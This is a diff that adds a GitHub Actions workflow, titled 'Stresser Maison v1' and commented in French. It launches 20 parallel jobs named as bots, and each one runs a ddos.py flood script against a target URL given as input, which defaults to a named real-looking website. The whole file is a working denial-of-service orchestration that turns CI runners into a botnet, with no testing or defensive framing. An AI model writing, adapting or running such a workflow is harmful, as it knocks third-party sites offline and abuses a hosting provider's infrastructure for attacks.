@@ -1,0 +1,36 @@
+name: Stresser Maison v1
+on:
+  workflow_dispatch:            # Lancement manuel via bouton "Run workflow"
+    inputs:
+      target:
+        description: 'URL de la cible'
+        required: true
+        default: 'https://popcornvf.fr'
+      duration:
+        description: 'Durée en secondes'
+        required: true
+        default: '300'
+      threads:
+        description: 'Threads par job'
+        required: true
+        default: '50'
+
+jobs:
+  attack:
+    runs-on: ubuntu-latest
+    strategy:
+      matrix:
+        bot: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20]  # 20 bots en parallèle
+      fail-fast: false
+      max-parallel: 20
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: '3.11'
+      - run: pip install requests urllib3
+      - name: Bot ${{ matrix.bot }} attaque la cible
+        run: |
+          python ddos.py -u "${{ github.event.inputs.target }}" \
+                         -m mix -t ${{ github.event.inputs.threads }} \
+                         -d ${{ github.event.inputs.duration }} --timeout 8
